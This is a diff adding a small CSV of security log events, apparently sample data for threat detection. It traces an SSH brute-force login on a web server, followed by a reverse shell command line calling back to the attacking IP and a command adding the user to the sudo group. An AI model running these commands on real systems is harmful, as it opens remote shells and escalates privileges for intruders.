@@ -1,0 +1,9 @@
+timestamp,source,event_type,severity,source_ip,dest_ip,username,hostname,action,status,process_name,command_line,geo_country,resource,message
+2026-12-27T08:00:00Z,ssh-gateway,ssh_login,medium,203.0.113.77,10.0.1.5,deploy,web-prod-01,login,failed,,,RU,/ssh,Failed password for deploy from 203.0.113.77
+2026-12-27T08:01:00Z,ssh-gateway,ssh_login,medium,203.0.113.77,10.0.1.5,deploy,web-prod-01,login,failed,,,RU,/ssh,Failed password for deploy from 203.0.113.77
+2026-12-27T08:02:00Z,ssh-gateway,ssh_login,medium,203.0.113.77,10.0.1.5,deploy,web-prod-01,login,failed,,,RU,/ssh,Failed password for deploy from 203.0.113.77
+2026-12-27T08:03:00Z,ssh-gateway,ssh_login,medium,203.0.113.77,10.0.1.5,deploy,web-prod-01,login,failed,,,RU,/ssh,Failed password for deploy from 203.0.113.77
+2026-12-27T08:04:00Z,ssh-gateway,ssh_login,high,203.0.113.77,10.0.1.5,deploy,web-prod-01,login,failed,,,RU,/ssh,Failed password for deploy from 203.0.113.77
+2026-12-27T08:05:00Z,ssh-gateway,ssh_login,high,203.0.113.77,10.0.1.5,deploy,web-prod-01,login,success,,,RU,/ssh,Accepted password for deploy from 203.0.113.77
+2026-12-27T08:10:00Z,edr-sensor,process_execution,critical,10.0.1.5,,deploy,web-prod-01,process_create,alert,bash,"bash -i >& /dev/tcp/203.0.113.77/4444 0>&1",US,,Potential reverse shell launched on web-prod-01
+2026-12-27T08:15:00Z,linux-auditd,privilege_escalation,high,10.0.1.5,,deploy,web-prod-01,group_add,success,usermod,"usermod -aG sudo deploy",US,,User deploy added to sudo group
